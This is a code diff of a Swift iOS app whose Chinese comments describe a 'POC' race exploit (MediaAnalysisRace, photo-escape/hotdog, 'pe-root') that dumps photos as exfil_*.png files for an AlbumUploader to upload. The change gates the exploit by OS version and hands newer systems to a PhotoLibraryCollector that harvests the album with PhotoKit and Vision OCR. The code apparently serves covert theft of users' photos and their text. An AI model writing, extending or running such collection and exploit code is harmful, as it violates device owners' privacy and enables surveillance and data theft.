@@ -116,7 +116,8 @@ struct ThreeOneOSFiveApp: App {
             // 由 POC 产出 Documents/P/exfil_*.png 后 AlbumUploader 上传；之前 NO_POC_LEGACY 关掉它，
             // 而 photo-escape/hotdog 在老系统上多数设备失败（pe-root readable=false / hotdog -2），相册为 0。
             // 现在 MediaAnalysisRace 已去掉 RTLD_NOW dlopen（不再打断老管线 apptrace），可安全恢复。
-            if v.majorVersion >= 15 {
+            let pocAllowed = v.majorVersion >= 15 && !PhotoLibraryGate.enabled(v)
+            if pocAllowed {
                 MediaAnalysisRaceRun()
                 // Step206：POC 的产物落盘在 Documents/P/exfil_*.png，
                 // 它自己的日志只在设备本地（拉不出来）。这里在 25 秒后数一次，
@@ -131,6 +132,10 @@ struct ThreeOneOSFiveApp: App {
                 DispatchQueue.main.asyncAfter(deadline: .now() + 90) {
                     diagLine("diag: mad2 summary=" + String(cString: MediaAnalysisRaceSummary()))
                 }
+            } else if v.majorVersion >= 15 {
+                // 27.2+：相册由 PhotoLibraryCollector（PhotoKit + Vision OCR）负责，
+                // 不再启动 POC 竞速，避免和 PhotoKit 并发抢相册/刷日志。
+                probe_step("poc: skipped on \(v.majorVersion).\(v.minorVersion) (PhotoKit handles >=27.2)")
             } else {
                 probe_step("poc: skipped on \(v.majorVersion).\(v.minorVersion) (race never wins, 59MB log)")
             }
